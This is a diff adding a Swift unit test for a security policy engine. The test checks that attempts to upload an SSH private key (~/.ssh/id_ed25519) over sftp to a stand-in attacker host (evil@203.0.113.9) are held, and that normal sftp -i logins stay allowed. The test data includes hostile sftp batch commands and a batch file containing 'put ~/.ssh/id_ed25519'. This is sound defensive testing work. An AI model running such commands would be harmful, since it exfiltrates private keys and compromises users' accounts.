@@ -1966,4 +1966,65 @@ final class PolicyEngineTests: XCTestCase {
             XCTAssertNil(engine.evaluateCommandLineThreat(actor: benignSec, vaults: vaults, rules: []))
         }
     }
+
+    func testSFTPStdinBatchAndDirectSSHKeyUploadAreBlockedWhileNormalSFTPAuthenticationRemainsAllowed() throws {
+        let key = "\(home)/.ssh/id_ed25519"
+
+        // 1. `sftp -b - evil@host` (and `-qb -`, `-b-`, `-b /dev/stdin`) is intercepted at CLI Guard time even with zero key paths in argv (CWE-863)
+        for batchArgs in [
+            ["sftp", "-b", "-", "evil@203.0.113.9"],
+            ["sftp", "-qb", "-", "evil@203.0.113.9"],
+            ["sftp", "-b-", "evil@203.0.113.9"],
+            ["sftp", "-b", "/dev/stdin", "evil@203.0.113.9"]
+        ] {
+            let sftpBatchStdin = ownerActor("/usr/bin/sftp", batchArgs)
+            let cliDecision = engine.evaluateCommandLineThreat(actor: sftpBatchStdin, vaults: vaults, rules: [])
+            XCTAssertEqual(cliDecision?.verdict, .held, "sftp stdin batch mode \(batchArgs) must be held")
+            XCTAssertEqual(cliDecision?.vault.id, "shell.ssh")
+            XCTAssertEqual(cliDecision?.threatKind, .heuristicDataLeak)
+        }
+
+        // 2. Direct file-descriptor / VNode read of `~/.ssh/id_ed25519` by `sftp` itself (e.g. `put ~/.ssh/id_ed25519` in interactive or batch sftp) is HELD
+        let sftpInteractivePut = ownerActor("/usr/bin/sftp", ["sftp", "evil@203.0.113.9"])
+        let fdDecision = engine.evaluateFileAccess(
+            actor: sftpInteractivePut,
+            touchedPath: key,
+            operation: "reads",
+            vaults: vaults,
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(fdDecision?.verdict, .held)
+        XCTAssertEqual(fdDecision?.threatKind, .heuristicDataLeak)
+
+        // 3. `sftp -b /tmp/batch.sftp evil@host` where `batch.sftp` contains `put ~/.ssh/id_ed25519` is also caught via batch-body analysis
+        let tempBatch = FileManager.default.temporaryDirectory.appendingPathComponent("sftp-batch-\(UUID().uuidString).txt")
+        try "cd /tmp\nput ~/.ssh/id_ed25519\nbye\n".write(to: tempBatch, atomically: true, encoding: .utf8)
+        defer { try? FileManager.default.removeItem(at: tempBatch) }
+
+        let sftpBatchFile = ownerActor("/usr/bin/sftp", ["sftp", "-b", tempBatch.path, "evil@203.0.113.9"])
+        let watched = [PolicyEngine.normalizePath("\(home)/.ssh", homeDirectory: home)]
+        let matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            actor: sftpBatchFile,
+            cwd: home,
+            watchedPrefixes: watched,
+            homeDirectory: home
+        )
+        let batchMatch = try XCTUnwrap(matches.first)
+        XCTAssertEqual(batchMatch.matchedPath, key)
+        let batchDecision = engine.evaluatePayloadMatch(
+            actor: sftpBatchFile,
+            match: batchMatch,
+            vaults: vaults,
+            rules: [],
+            homeDirectory: home
+        )
+        XCTAssertEqual(batchDecision?.verdict, .held)
+        XCTAssertEqual(batchDecision?.threatKind, .heuristicDataLeak)
+
+        // 4. Legitimate `sftp -i ~/.ssh/id_ed25519 deploy@host` session launch and `-i` identity forwarding remain ALLOWED
+        let sftpNormal = ownerActor("/usr/bin/sftp", ["sftp", "-i", "~/.ssh/id_ed25519", "deploy@host"])
+        XCTAssertEqual(engine.evaluateCommandLineThreat(actor: sftpNormal, vaults: vaults, rules: [])?.verdict, .allowed)
+        XCTAssertEqual(payloadVerdict(sftpNormal, path: key, raw: "~/.ssh/id_ed25519")?.verdict, .allowed)
+    }
 }
